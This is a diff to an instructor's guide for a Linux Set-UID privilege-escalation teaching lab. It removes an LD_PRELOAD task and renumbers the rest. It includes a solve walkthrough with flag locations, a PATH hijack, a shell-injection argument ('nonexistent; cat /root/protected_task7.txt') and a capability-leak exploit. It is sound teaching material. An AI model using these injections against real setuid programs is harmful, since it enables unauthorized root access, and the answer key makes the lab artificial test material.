@@ -5,7 +5,7 @@ two parts:
 
 1. **Architecture** — how the whole package fits together and why it's
    built the way it is.
-2. **Walkthrough** — a full solve of all 9 tasks, command by command,
+2. **Walkthrough** — a full solve of all 8 tasks, command by command,
    so you can test-run the lab yourself before assigning it.
 
 ---
@@ -18,7 +18,7 @@ two parts:
 |---|---|
 | `topology.yml` | What machine(s) get created in OpenStack (image, flavor, network). |
 | `variables.yml` | APG ("Automated Pool Generation") variables — the platform generates one random value per variable, **per sandbox**, before provisioning runs. |
-| `training.json` | The levels the student sees: intro, access, then 9 graded tasks, each with content, hints, point value, and the *name* of the APG variable that holds the correct answer. |
+| `training.json` | The levels the student sees: intro, access, then 8 graded tasks, each with content, hints, point value, and the *name* of the APG variable that holds the correct answer. |
 
 `provisioning/` is not read by the platform directly — it's handed to
 Ansible, which runs *inside* each freshly-created sandbox, with the
@@ -58,7 +58,7 @@ secret_t6:                  Task 6 level:                  protected_task6.txt.j
 
 The same pattern repeats for every task; only *where* the secret ends
 up differs (an environment variable for Tasks 1–5, a protected file
-for Tasks 6–8, a line appended to a file for Task 9).
+for Tasks 6–7, a line appended to a file for Task 8).
 
 ### 1.3 Why there's a custom sudo wrapper instead of real sudo
 
@@ -72,7 +72,7 @@ So this package:
   tasks), and
 - replaces it with **one** narrow, auditable privilege: a NOPASSWD
   sudo rule that lets `seed` run exactly one script,
-  `/usr/local/sbin/make_setuid_root <root|user1> <path>`
+  `/usr/local/sbin/make_setuid_root root <path>`
   (`provisioning/files/make_setuid_root`).
 
 That script is the only way a student can turn a binary into a
@@ -99,14 +99,12 @@ stripping step won't catch it and you'll need to adjust the playbook.
 | 4 | ✅ (`task4_system_env.c`) | — | set internally by the program via `setenv()`, pre-`system()` |
 | 5 | ✅ (`task5_setuid_printenv.c`) | ✅ (as root) | embedded in the binary, only printed once `geteuid()==0` |
 | 6 | ✅ (`task6_vulnerable_ls.c`) | ✅ (as root) | `/root/protected_task6.txt` |
-| 7 | ✅ (`task7_vuln.c`, twice) | ✅ (once as root, once as `user1`) | `/root/protected_task7.txt` |
-| 8 | ✅ (`task8_safe_reader.c`) | ✅ (as root) | `/root/protected_task8.txt` |
-| 9 | ✅ (`task9_capleak.c`) | ✅ (as root) | `/root/.task9_secret` (0600), appended to `/var/lib/task9/protected.txt` |
+| 7 | ✅ (`task7_safe_reader.c`) | ✅ (as root) | `/root/protected_task7.txt` |
+| 8 | ✅ (`task8_capleak.c`) | ✅ (as root) | `/root/.task8_secret` (0600), appended to `/var/lib/task8/protected.txt` |
 
 Provisioning only pre-installs things a sysadmin would have installed
-*before* the student ever logged in: the stub `liblicense.so` for Task
-7, the `user1` test account, the protected flag files, and the sudo
-wrapper. Everything with actual vulnerable logic, the student writes
+*before* the student ever logged in: the protected flag files and the
+sudo wrapper. Everything with actual vulnerable logic, the student writes
 and compiles themselves — that's deliberate, it's what makes this a
 *lab* and not just "run this binary."
 
@@ -124,7 +122,7 @@ a shell init file.
 
 ### 1.5 Why a single host
 
-All nine tasks are **local** privilege-escalation exercises — nothing
+All eight tasks are **local** privilege-escalation exercises — nothing
 here involves scanning a second machine or moving across a network, so
 one `seed` host (flavor `m1.medium`) is sufcient. Contrast with
 `library-junior-hacker`, which genuinely needs attacker + server +
@@ -150,10 +148,10 @@ below if that looks unfamiliar).
 > teaching — so the token never touches your login shell's environment,
 > and `env`/`printenv` shows nothing task-related. You have to actually
 > compile and run (or at least read) each task's own program to get its
-> flag. Task 9 had the same problem in a different form (its flag was a
+> flag. Task 8 had the same problem in a different form (its flag was a
 > literal string sitting in the given `.c` source, readable by `cat`
 > with zero exploitation) — that's fixed too: the real secret now lives
-> in `/root/.task9_secret` (root-owned, mode 0600), which the program
+> in `/root/.task8_secret` (root-owned, mode 0600), which the program
 > can only read during the brief window it's still genuinely running as
 > root, before it drops privilege.
 
@@ -231,9 +229,9 @@ it. The program only prints its embedded `LAB_TOKEN_T5` once
 `geteuid() == 0`, i.e. once the Set-UID step has genuinely taken
 effect — run it before that step and it tells you so instead. That a
 privileged process can be handed attacker-controlled environment
-variables is the root cause of Tasks 6–7.
+variables is the root cause of Task 6.
 
-### Task 6 — PATH hijack (4 pts)
+### Task 6 — PATH hijack (5 pts)
 
 ```bash
 cd ~/lab/task6
@@ -263,58 +261,14 @@ executes **your** script with root's privileges.
 > or re-point `/bin/sh` for testing purposes, exactly as the original
 > SEED handout describes for this exact situation.
 
-### Task 7 — LD_PRELOAD and secure-execution mode (4 pts)
+### Task 7 — `system()` vs `execve()`: shell injection (5 pts)
 
 ```bash
 cd ~/lab/task7
-gcc -o licensed_reader task7_vuln.c -llicense
-cp licensed_reader licensed_reader_root
-cp licensed_reader licensed_reader_user1
-sudo /usr/local/sbin/make_setuid_root root  $(pwd)/licensed_reader_root
-sudo /usr/local/sbin/make_setuid_root user1 $(pwd)/licensed_reader_user1
-
-cat > evil.c << 'EOF'
-int check_license(void) { return 1; }
-EOF
-gcc -fPIC -shared -o evil.so evil.c
-
-# Case A: you (seed) run the root-owned copy
-LD_PRELOAD=$(pwd)/evil.so ./licensed_reader_root
-# -> "License check failed." (LD_PRELOAD dropped)
-
-# Case B: you (seed) run the user1-owned copy
-LD_PRELOAD=$(pwd)/evil.so ./licensed_reader_user1
-# -> "License check failed." (LD_PRELOAD dropped here too)
-
-# Case C: user1 runs their OWN copy
-cat ~/lab/task7/user1_password.txt      # get the password
-su user1
-LD_PRELOAD=/home/seed/lab/task7/evil.so /home/seed/lab/task7/licensed_reader_user1
-# -> prints /root/protected_task7.txt   <-- this is the one that works
-exit
-```
-
-**Why (the nuance this task is built to teach):** the dynamic linker
-enables *secure-execution mode* whenever a process's real and
-effective IDs differ — i.e. whenever a genuine privilege change is
-happening — and in that mode it silently drops `LD_PRELOAD` and
-`LD_LIBRARY_PATH`. Both Case A (seed → root) and Case B (seed → user1)
-are genuine privilege changes, so both get the override dropped.
-Case C is different: `user1` running a binary *owned by user1* doesn't
-change anybody's effective privilege at all (ruid == euid == user1),
-so there's no privilege boundary for the linker to defend, and
-`LD_PRELOAD` behaves completely normally. **The real lesson:** the
-danger isn't "root" specifically — it's whether invoking the binary
-actually elevates you.
-
-### Task 8 — `system()` vs `execve()`: shell injection (3 pts)
-
-```bash
-cd ~/lab/task8
-gcc -o safe_reader task8_safe_reader.c
+gcc -o safe_reader task7_safe_reader.c
 sudo /usr/local/sbin/make_setuid_root root $(pwd)/safe_reader
 
-./safe_reader "nonexistent; cat /root/protected_task8.txt"
+./safe_reader "nonexistent; cat /root/protected_task7.txt"
 ```
 
 **Why:** the program builds the string
@@ -326,20 +280,20 @@ interpreted by the shell, not treated as a literal filename. Vince's
 itself is the attack surface, independent of what the C code does
 with the result.
 
-### Task 9 — Capability leaking (1 pt)
+### Task 8 — Capability leaking (2 pts)
 
 ```bash
-cd ~/lab/task9
-cat /root/.task9_secret          # try this first: permission denied
-gcc -o capleak task9_capleak.c
+cd ~/lab/task8
+cat /root/.task8_secret          # try this first: permission denied
+gcc -o capleak task8_capleak.c
 sudo /usr/local/sbin/make_setuid_root root $(pwd)/capleak
 
 ./capleak
-cat /var/lib/task9/protected.txt
+cat /var/lib/task8/protected.txt
 ```
 
-**Why:** the program opens `/var/lib/task9/protected.txt`
-(`O_RDWR|O_APPEND`) *and* reads `/root/.task9_secret` (root-owned, mode
+**Why:** the program opens `/var/lib/task8/protected.txt`
+(`O_RDWR|O_APPEND`) *and* reads `/root/.task8_secret` (root-owned, mode
 0600) while still running as root, *then* calls `setuid(getuid())` to
 permanently drop its privilege, *then* `fork()`s. `setuid()` changes
 the process's user ID, but it has **no effect on already-open file
@@ -363,8 +317,7 @@ assume everything downstream is now safe.
 | 3 | 2 | printed by `execenv` itself, only in `with-envp` mode |
 | 4 | 1 | printed by `sysenv` itself (sets `LAB_TOKEN_T4` internally, pre-`system()`) |
 | 5 | 2 | printed by `setuid_printenv`, only once it's genuinely running as Set-UID root |
-| 6 | 4 | `/root/protected_task6.txt` (via PATH hijack) |
-| 7 | 4 | `/root/protected_task7.txt` (via LD_PRELOAD, user1-as-user1 case) |
-| 8 | 3 | `/root/protected_task8.txt` (via `;` shell injection) |
-| 9 | 1 | appended line in `/var/lib/task9/protected.txt` |
+| 6 | 5 | `/root/protected_task6.txt` (via PATH hijack) |
+| 7 | 5 | `/root/protected_task7.txt` (via `;` shell injection) |
+| 8 | 2 | appended line in `/var/lib/task8/protected.txt` |
 | **Total** | **20** | |
